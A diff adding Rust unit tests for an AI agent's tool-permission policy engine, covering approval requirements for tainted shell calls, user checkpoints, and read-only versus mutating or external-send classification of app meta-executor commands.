+            .unwrap();
+        match dec_tainted {
+            PolicyDecision::RequireApproval {
+                reason,
+                tainted_guard,
+                kind,
+            } => {
+                assert!(tainted_guard);
+                assert_eq!(kind, ApprovalKind::SystemCommand);
+                assert!(reason.starts_with("[TAINTED INPUT GUARD] [SYSTEM IMPACT] "));
+            }
+            other => panic!("expected RequireApproval, got {other:?}"),
+        }
+
+        assert_eq!(
+            classify_approval_kind("shell__run", &json!({}), "test"),
+            ApprovalKind::SystemCommand
+        );
+        assert_eq!(
+            classify_approval_kind("pdf__page_delete", &json!({}), "test"),
+            ApprovalKind::DestructiveTool
+        );
+        assert_eq!(
+            classify_approval_kind("mail__send", &json!({}), "test"),
+            ApprovalKind::ExternalAction
+        );
+    }
+
+    #[test]
+    fn request_user_checkpoint_validates_and_respects_disabled_override() {
+        let tmp = TempDir::new().unwrap();
+        let ws = tmp.path().join("ws");
+        std::fs::create_dir_all(&ws).unwrap();
+
+        let engine = PolicyEngine::new(BTreeMap::new(), BTreeMap::new())
+            .with_hitl_level(HitlLevel::SystemOnly);
+
+        // Valid checkpoint -> RequireApproval(IntermediateCheckpoint) even under SystemOnly
+        let (dec, _) = engine
+            .evaluate(
+                "request_user_checkpoint",
+                &json!({
+                    "summary": "Completed draft BOM extraction",
+                    "intermediate_results": ["bom_draft.csv"],
+                    "question": "Proceed to pricing?"
+                }),
+                &ws,
+                None,
+                false,
+            )
+            .unwrap();
+        match dec {
+            PolicyDecision::RequireApproval {
+                reason,
+                tainted_guard,
+                kind,
+            } => {
+                assert!(!tainted_guard);
+                assert_eq!(kind, ApprovalKind::IntermediateCheckpoint);
+                assert!(reason.starts_with("[INTERMEDIATE CHECKPOINT] Completed draft BOM extraction"));
+                assert!(reason.contains("- bom_draft.csv"));
+            }
+            other => panic!("expected RequireApproval, got {other:?}"),
+        }
+
+        // Invalid checkpoint args return Err("Invalid request_user_checkpoint: ...")
+        let err = engine
+            .evaluate(
+                "request_user_checkpoint",
+                &json!({
+                    "summary": "Nothing produced yet",
+                    "intermediate_results": []
+                }),
+                &ws,
+                None,
+                false,
+            )
+            .unwrap_err();
+        assert!(err.starts_with("Invalid request_user_checkpoint: "));
+
+        // Disabled override -> Denied
+        let mut overrides = BTreeMap::new();
+        overrides.insert(
+            "request_user_checkpoint".to_string(),
+            PermissionTier::Disabled,
+        );
+        let disabled_engine = PolicyEngine::new(overrides, BTreeMap::new());
+        let (denied, _) = disabled_engine
+            .evaluate(
+                "request_user_checkpoint",
+                &json!({
+                    "summary": "Draft ready",
+                    "intermediate_results": ["a.docx"]
+                }),
+                &ws,
+                None,
+                false,
+            )
+            .unwrap();
+        assert!(matches!(denied, PolicyDecision::Denied { .. }));
+
+        // TOML serde fallback check for PolicyConfig
+        let parsed_toml: agent_types::AppConfig = toml::from_str("[policy]\nallow_external_read = true\n").unwrap();
+        assert_eq!(parsed_toml.policy.hitl_level, HitlLevel::Balanced);
+        let strict_toml: agent_types::AppConfig = toml::from_str("[policy]\nhitl_level = \"strict\"\n").unwrap();
+        assert_eq!(strict_toml.policy.hitl_level, HitlLevel::Strict);
+    }
+
+    #[test]
+    fn photo_film_mail_note_meta_executors_classify_readonly_and_mutating_commands() {
+        let engine = PolicyEngine::new(BTreeMap::new(), BTreeMap::new())
+            .with_hitl_level(HitlLevel::Balanced);
+        let ws = std::env::temp_dir();
+
+        // ReadOnly subcommands
+        assert_eq!(
+            engine.classify_with_args("photo__command_run", &json!({"id": "type.fonts", "params": {}})),
+            PermissionTier::ReadOnly
+        );
+        assert_eq!(
+            engine.classify_with_args("photo__command_run", &json!({"id": "layer.list", "params": {}})),
+            PermissionTier::ReadOnly
+        );
+        assert_eq!(
+            engine.classify_with_args("photo__command_run", &json!({"id": "session.inspect", "params": {}})),
+            PermissionTier::ReadOnly
+        );
+        assert_eq!(
+            engine.classify_with_args(
+                "photo__command_batch",
+                &json!({"steps": [{"id": "type.fonts"}, {"id": "layer.list"}]})
+            ),
+            PermissionTier::ReadOnly
+        );
+        assert_eq!(
+            engine.classify_with_args(
+                "film__command_run",
+                &json!({"id": "session.inspect", "params": {}})
+            ),
+            PermissionTier::ReadOnly
+        );
+        assert_eq!(
+            engine.classify_with_args(
+                "film__command_batch",
+                &json!({"steps": [{"id": "inspect.sequence"}]})
+            ),
+            PermissionTier::ReadOnly
+        );
+        assert_eq!(
+            engine.classify_with_args("mail__execute", &json!({"command": "mail.listMessages"})),
+            PermissionTier::ReadOnly
+        );
+        assert_eq!(
+            engine.classify_with_args(
+                "mail__batch",
+                &json!({"commands": [{"command": "mail.listFolders"}, {"command": "mail.list"}]})
+            ),
+            PermissionTier::ReadOnly
+        );
+        assert_eq!(
+            engine.classify_with_args("note__execute", &json!({"command": "notebook.list"})),
+            PermissionTier::ReadOnly
+        );
+
+        // Mutating subcommands -> DraftWrite (even in mixed batch)
+        assert_eq!(
+            engine.classify_with_args(
+                "photo__command_batch",
+                &json!({"steps": [{"id": "type.fonts"}, {"id": "type.create"}]})
+            ),
+            PermissionTier::DraftWrite
+        );
+        assert_eq!(
+            engine.classify_with_args(
+                "film__command_batch",
+                &json!({"steps": [{"id": "session.inspect"}, {"id": "timeline.place"}]})
+            ),
+            PermissionTier::DraftWrite
+        );
+        assert_eq!(
+            engine.classify_with_args("note__execute", &json!({"command": "node.create"})),
+            PermissionTier::DraftWrite
+        );
+
+        // Mail external send inside meta-executor -> ExternalSideEffect under Balanced
+        assert_eq!(
+            engine.classify_with_args("mail__execute", &json!({"command": "mail.send"})),
+            PermissionTier::ExternalSideEffect
+        );
+        assert_eq!(
+            engine.classify_with_args(
+                "mail__batch",
+                &json!({"commands": [{"command": "mail.list"}, {"command": "compose.send"}]})
+            ),
+            PermissionTier::ExternalSideEffect
+        );
+
+        // System-impact escape inside photo/film/mail/note meta-executors -> ExternalSideEffect
+        let (dec, _) = engine
+            .evaluate(
+                "photo__command_run",
+                &json!({"id": "plugin.install", "params": {}}),
+                &ws,
+                None,
+                false,
+            )
+            .unwrap();
+        assert!(matches!(dec, PolicyDecision::RequireApproval { .. }));
     }
 }
